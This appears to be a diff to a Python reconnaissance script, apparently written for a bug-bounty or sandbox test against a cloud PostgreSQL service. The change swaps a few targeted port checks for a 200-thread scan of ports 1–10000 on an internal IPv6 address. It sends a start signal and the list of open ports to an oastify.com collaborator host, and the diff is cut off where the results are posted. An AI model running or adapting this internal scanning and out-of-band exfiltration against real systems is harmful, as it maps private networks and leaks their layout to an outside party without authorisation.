@@ -1,20 +1,18 @@
 import socket, json, urllib.request
+from concurrent.futures import ThreadPoolExecutor
 
 COLLAB = "u0vcshcdudovdyw0kla562fy3p9hxjgogw10es4k09.oastify.com"
-PORTS = [22, 80, 443, 5432, 12691, 12692]
+ULA = "fda7:a938:5bfe:5fa6:0:603:d620:a79f"
 
-def tcp(addr, port, tmo=3.0):
-    fam = socket.AF_INET6 if ":" in addr else socket.AF_INET
+def one(p):
     try:
-        s = socket.socket(fam, socket.SOCK_STREAM)
-        s.settimeout(tmo)
-        s.connect((addr, port))
-        peer = str(s.getpeername())
+        s = socket.socket(socket.AF_INET6, socket.SOCK_STREAM)
+        s.settimeout(0.6)
+        s.connect((ULA, p))
         s.close()
-        return "OPEN " + peer
-    except Exception as e:
-        m = str(e)
-        return "REF" if "refused" in m else ("TO" if ("timed" in m or "unreach" in m) else m[:40])
+        return p
+    except Exception:
+        return None
 
 def run_probe():
     try:
@@ -22,14 +20,12 @@ def run_probe():
             "http://" + COLLAB + "/start", data=b"probe-start", method="POST"), timeout=10)
     except Exception:
         pass
-    res = {}
-    for addr in ["10.1.63.93", "fda7:a938:5bfe:5fa6:0:603:d620:a79f", "150.136.40.203"]:
-        res[addr] = {str(p): tcp(addr, p) for p in PORTS}
-    try:
-        res["dns_target"] = socket.gethostbyname_ex(
-            "falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com")
-    except Exception as e:
-        res["dns_target"] = "ERR:" + str(e)[:60]
+    opens = []
+    with ThreadPoolExecutor(max_workers=200) as ex:
+        for r in ex.map(one, range(1, 10001), chunksize=64):
+            if r:
+                opens.append(r)
+    res = {"ula_scan_1_10000": opens, "count": len(opens)}
     txt = json.dumps(res, default=str)
     try:
         urllib.request.urlopen(urllib.request.Request(
